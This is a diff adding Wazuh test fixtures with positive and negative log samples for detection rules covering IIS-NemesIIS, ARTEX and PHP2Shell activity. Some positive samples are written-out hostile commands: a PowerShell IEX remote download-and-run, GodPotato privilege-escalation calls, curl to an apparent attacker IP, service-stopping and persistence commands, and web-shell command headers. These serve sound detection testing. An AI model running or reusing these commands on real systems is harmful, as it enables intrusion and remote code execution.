@@ -1,0 +1,392 @@
+{
+  "_comment": "Wazuh 4.x test fixtures (Dec 2026 review). Covers positive and negative/FP-check cases for IIS-NemesIIS (100238-100250, 100300-100304), ARTEX (100268-100276), and PHP2Shell (100216-100219). Use with wazuh-logtest inside wazuh/wazuh-manager:4.14.9 or regex smoke checks.",
+  "cases": [
+    {
+      "rule_id": "100238",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "cmd.exe /c route print" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "cmd.exe /c echo ok" }
+      ]
+    },
+    {
+      "rule_id": "100239",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.newProcessName", "value": "C:\\ProgramData\\GodPotato-NET4.exe" },
+        { "field": "win.eventdata.newProcessName", "value": "C:\\\\ProgramData\\\\GodPotato-NET4.exe" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.newProcessName", "value": "C:\\Windows\\System32\\cmd.exe" }
+      ]
+    },
+    {
+      "rule_id": "100240",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "GodPotato-NET4.exe -cmd \"cmd /c whoami\"" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "mycli.exe -cmd build -p prod" },
+        { "field": "win.eventdata.commandLine", "value": "tool.exe -cmd \"run\" -p 8080" }
+      ]
+    },
+    {
+      "rule_id": "100303",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.parentProcessName": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "win.eventdata.commandLine": "gp.exe -cmd \"whoami\"" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.parentProcessName": "C:\\Windows\\System32\\cmd.exe", "win.eventdata.commandLine": "mycli.exe -cmd build -p prod" } }
+      ]
+    },
+    {
+      "rule_id": "100301",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com\"" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Get-Service W3SVC\"" } }
+      ]
+    },
+    {
+      "rule_id": "100241",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -c \"IEX (New-Object Net.WebClient).DownloadString('https://a.trycloudflare.com/x.txt')\"" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com\"" } }
+      ]
+    },
+    {
+      "rule_id": "100242",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "file", "value": "C:\\ProgramData\\WinHost\\sub\\agent.exe" },
+        { "field": "file", "value": "C:\\Fake\\Windows\\System32\\mrmcoreR.dll" },
+        { "field": "file", "value": "C:\\Users\\Public\\mcbuilder.exe" },
+        { "field": "file", "value": "C:\\ProgramData\\cache\\datacheck.js" }
+      ],
+      "negative": [
+        { "field": "file", "value": "C:\\Windows\\System32\\mrmcoreR.dll" },
+        { "field": "file", "value": "C:\\Windows\\SysWOW64\\mcbuilder.exe" }
+      ]
+    },
+    {
+      "rule_id": "100243",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "C:\\ProgramData\\WinHost\\winhost.exe --run" },
+        { "field": "win.eventdata.commandLine", "value": "schtasks.exe /Create /TN UpdateIntegrity /TR cmd" },
+        { "field": "win.eventdata.commandLine", "value": "Register-ScheduledTask -TaskName UpdateIntegrity" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "cmd.exe /c dir C:\\Windows\\System32\\mcbuilder.exe" },
+        { "field": "win.eventdata.commandLine", "value": "notepad.exe C:\\notes\\mcbuilder.exe.txt" }
+      ]
+    },
+    {
+      "rule_id": "100300",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.newProcessName", "value": "C:\\Users\\Public\\mcbuilder.exe" },
+        { "field": "win.eventdata.newProcessName", "value": "C:\\Fake\\Windows\\System32\\mcbuilder.exe" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.newProcessName", "value": "C:\\Windows\\System32\\mcbuilder.exe" },
+        { "field": "win.eventdata.newProcessName", "value": "C:\\Windows\\SysWOW64\\mcbuilder.exe" },
+        { "field": "win.eventdata.newProcessName", "value": "\\\\?\\C:\\Windows\\System32\\mcbuilder.exe" }
+      ]
+    },
+    {
+      "rule_id": "100244",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe", "win.eventdata.commandLine": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\DeviceHealth_123\\project.xml" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe", "win.eventdata.commandLine": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\MyApp\\build.csproj" } }
+      ]
+    },
+    {
+      "rule_id": "100304",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe", "win.eventdata.subjectUserSid": "S-1-5-18", "win.eventdata.commandLine": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\DeviceHealth_123\\x.xml" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.newProcessName": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe", "win.eventdata.subjectUserSid": "S-1-5-21-1001", "win.eventdata.commandLine": "MSBuild.exe /nologo /v:q /nr:false /m:1 C:\\ProgramData\\MyApp\\build.csproj" } }
+      ]
+    },
+    {
+      "rule_id": "100245",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "csc.exe /out:x.dll C:\\Windows\\TEMP\\x9k2m1\\abc12345.0.cs" },
+        { "field": "win.eventdata.commandLine", "value": "cvtres.exe /NOLOGO C:\\Windows\\TEMP\\RES1234.tmp" },
+        { "field": "win.eventdata.commandLine", "value": "schtasks.exe /Delete /TN \\Microsoft\\Windows\\DeviceHealth\\Update /F" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "schtasks.exe /Delete /TN MyTask /F" }
+      ]
+    },
+    {
+      "rule_id": "100246",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "file", "value": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\DeviceHealth\\sub\\task1" },
+        { "field": "file", "value": "C:\\ProgramData\\DeviceHealth_marker_42.txt" }
+      ],
+      "negative": [
+        { "field": "file", "value": "C:\\ProgramData\\Other\\payload.dat" }
+      ]
+    },
+    {
+      "rule_id": "100247",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "net.exe stop \"SQL Server (MSSQLSERVER)\"" },
+        { "field": "win.eventdata.commandLine", "value": "wmic.exe service where \"name like 'mssql%'\" call stopservice" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "net.exe stop wuauserv" }
+      ]
+    },
+    {
+      "rule_id": "100305",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "fields": { "win.eventdata.parentProcessName": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com\"" } }
+      ],
+      "negative": [
+        { "fields": { "win.eventdata.parentProcessName": "C:\\Windows\\explorer.exe", "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Test-NetConnection demo.trycloudflare.com\"" } },
+        { "fields": { "win.eventdata.parentProcessName": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "win.eventdata.newProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "win.eventdata.commandLine": "powershell.exe -Command \"Get-Service W3SVC\"" } }
+      ]
+    },
+    {
+      "rule_id": "100248",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "raw": "2026-12-20 12:00:00 POST /default.aspx X-Cmd: whoami 200" },
+        { "raw": "2026-12-20 12:00:01 10.0.0.5 GET /default.aspx a=1&x-cmd=whoami 443 - 198.51.100.10 curl/8.0 200 0 0 12" },
+        { "raw": "198.51.100.10 - - [20/Dec/2026:12:00:00 +0000] \"GET /default.aspx?x-cmd=1 HTTP/1.1\" 200 100 \"-\" \"curl\"" }
+      ],
+      "negative": [
+        { "raw": "198.51.100.10 - - [20/Dec/2026:12:00:00 +0000] \"GET /default.aspx?max-cmd=1 HTTP/1.1\" 200 100 \"-\" \"Mozilla/5.0\"" },
+        { "raw": "2026-12-20 12:00:02 10.0.0.5 GET /default.aspx max-cmd=1 443 - 198.51.100.10 Mozilla/5.0 200 0 0 5" }
+      ]
+    },
+    {
+      "rule_id": "100306",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "raw": "{\"uri\":\"/Default.aspx\",\"X-Cmd\":\"whoami\"}" }
+      ],
+      "negative": [
+        { "raw": "{\"uri\":\"/Default.aspx\",\"max-cmd\":\"1\"}" }
+      ]
+    },
+    {
+      "rule_id": "100249",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "raw": "GET /a.aspx NEMESIIS-RCE 200" }
+      ],
+      "negative": [
+        { "raw": "GET /index.html Mozilla/5.0 200" }
+      ]
+    },
+    {
+      "rule_id": "100250",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "raw": "GET /favicon.ico 198.211.104.54 200" }
+      ],
+      "negative": [
+        { "raw": "GET /favicon.ico 198.51.100.20 200" }
+      ]
+    },
+    {
+      "rule_id": "100302",
+      "pack": "IIS-NemesIIS",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "curl.exe http://198.211.104.54/favicon.ico" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "curl.exe http://198.51.100.20/" }
+      ]
+    },
+    {
+      "rule_id": "100268",
+      "pack": "ARTEX",
+      "positive": [
+        { "field": "file", "value": "C:\\ProgramData\\artx5v\\state.db" }
+      ],
+      "negative": [
+        { "field": "file", "value": "C:\\ProgramData\\artifact\\state.db" }
+      ]
+    },
+    {
+      "rule_id": "100269",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "aws iam create-role --role-name artx-exec" },
+        { "raw": "aws iam create-role --role-name artxAdmin" },
+        { "raw": "assumed arn:aws:iam::123456789012:role/artxRole" },
+        { "raw": "whoami # art18-recon" }
+      ],
+      "negative": [
+        { "raw": "startx -- :0" },
+        { "raw": "partx -l /dev/sda" },
+        { "raw": "cp artifact.zip /tmp/" },
+        { "raw": "smartx status" }
+      ]
+    },
+    {
+      "rule_id": "100276",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "{\"eventName\":\"AssumeRole\",\"requestParameters\":{\"roleArn\":\"arn:aws:iam::123456789012:role/artxRole\"}}" },
+        { "raw": "{\"eventName\":\"CreateRole\",\"requestParameters\":{\"roleName\":\"artxRole\"}}" }
+      ],
+      "negative": [
+        { "raw": "{\"eventName\":\"PutObject\",\"key\":\"build/artifact.zip\"}" }
+      ]
+    },
+    {
+      "rule_id": "100277",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "{\"aws\":{\"eventSource\":\"iam.amazonaws.com\",\"eventName\":\"CreateRole\",\"requestParameters\":{\"roleName\":\"artxRole\"}}}" }
+      ],
+      "negative": [
+        { "raw": "{\"aws\":{\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"PutObject\",\"requestParameters\":{\"key\":\"build/artifact.zip\"}}}" }
+      ]
+    },
+    {
+      "rule_id": "100275",
+      "pack": "ARTEX",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "aws iam create-role --role-name artx-admin" },
+        { "field": "win.eventdata.commandLine", "value": "aws iam create-role --role-name artxRole" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "copy artifact.zip C:\\Temp\\" }
+      ]
+    },
+    {
+      "rule_id": "100270",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "GET / HTTP/1.1 200 \"User-Agent: CORVID/1.0\"" },
+        { "raw": "GET / HTTP/1.1 200 \"User-Agent: CORVID-agent\"" }
+      ],
+      "negative": [
+        { "raw": "GET /blog/corvid-birds.html HTTP/1.1 200" },
+        { "raw": "GET /api/CORVID/info HTTP/1.1 200" },
+        { "raw": "GET / HTTP/1.1 200 \"User-Agent: CORVID-foo\"" },
+        { "raw": "GET / HTTP/1.1 200 \"User-Agent: CORVID/1.0/extra\"" },
+        { "raw": "GET /TEST HTTP/1.1 200 \"TEST/1.0\"" }
+      ]
+    },
+    {
+      "rule_id": "100271",
+      "pack": "ARTEX",
+      "positive": [
+        { "field": "file", "value": "C:\\Users\\Public\\svchost.exe" },
+        { "field": "file", "value": "C:\\Fake\\Windows\\System32\\svchost.exe" },
+        { "field": "file", "value": "C:\\ProgramData\\obs\\graphics-hook-filter64.dll" }
+      ],
+      "negative": [
+        { "field": "file", "value": "C:\\Windows\\System32\\svchost.exe" },
+        { "field": "file", "value": "C:\\Windows\\SysWOW64\\svchost.exe" }
+      ]
+    },
+    {
+      "rule_id": "100272",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "SHA256: 49fe70419fd19b81ca8d730a6ef7c1ec71b681d60b390761070d42686c7d2068" }
+      ],
+      "negative": [
+        { "raw": "SHA256: 0000000000000000000000000000000000000000000000000000000000000000" }
+      ]
+    },
+    {
+      "rule_id": "100273",
+      "pack": "ARTEX",
+      "positive": [
+        { "raw": "connect nginxmysql.com" },
+        { "raw": "connect 45.153.126.223" }
+      ],
+      "negative": [
+        { "raw": "connect example.com" }
+      ]
+    },
+    {
+      "rule_id": "100274",
+      "pack": "ARTEX",
+      "positive": [
+        { "field": "win.eventdata.commandLine", "value": "curl https://www.ddduuuppp.com/" }
+      ],
+      "negative": [
+        { "field": "win.eventdata.commandLine", "value": "curl https://example.com/" }
+      ]
+    },
+    {
+      "rule_id": "100216",
+      "pack": "PHP2Shell",
+      "positive": [
+        { "raw": "GET / \"php2shell-verify/1.0\"" },
+        { "raw": "GET / \"php2shell-109618\"" }
+      ],
+      "negative": [
+        { "raw": "GET / \"curl/8.5.0\"" }
+      ]
+    },
+    {
+      "rule_id": "100217",
+      "pack": "PHP2Shell",
+      "positive": [
+        { "raw": "Content-Type: multipart/form-data; boundary=B7kQpoc618" },
+        { "raw": "Content-Type: multipart/form-data; boundary=\"B7kQpoc618\"" },
+        { "raw": "Content-Type: multipart/form-data; boundary=\"----php2shelld656557dacfa4fbc\"" },
+        { "raw": "Cookie: PHPSESSID=a1b2c3d4" },
+        { "raw": "name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\np2sprobec982a06c" }
+      ],
+      "negative": [
+        { "raw": "Content-Type: multipart/form-data; boundary=\"----WebKitFormBoundary123\"" },
+        { "raw": "Cookie: PHPSESSID=deadbeef" }
+      ]
+    },
+    {
+      "rule_id": "100218",
+      "pack": "PHP2Shell",
+      "positive": [
+        { "field": "file", "value": "/tmp/nfs" }
+      ],
+      "negative": [
+        { "field": "file", "value": "/tmp/nfs-client.log" }
+      ]
+    },
+    {
+      "rule_id": "100219",
+      "pack": "PHP2Shell",
+      "positive": [
+        { "raw": "exe=\"/tmp/nfs\" a0=\"./nfs\" a1=\"php\"" },
+        { "raw": "exe=\"/bin/sh\" a0=\"sh\" a1=\"./nfs\" a2=\"php\"" },
+        { "raw": "exe=\"/bin/sh\" a0=\"/bin/sh\" a1=\"./nfs\" a2=\"php\"" },
+        { "raw": "exe=\"/bin/sh\" a0=\"sh\" a1=\"-c\" a2=\"./nfs php\"" }
+      ],
+      "negative": [
+        { "raw": "exe=\"/bin/echo\" a0=\"echo\" a1=\"nfs\" a2=\"php\"" },
+        { "raw": "exe=\"/usr/sbin/mount.nfs\" a0=\"mount.nfs\" a1=\"10.0.0.5:/x\"" }
+      ]
+    }
+  ]
+}
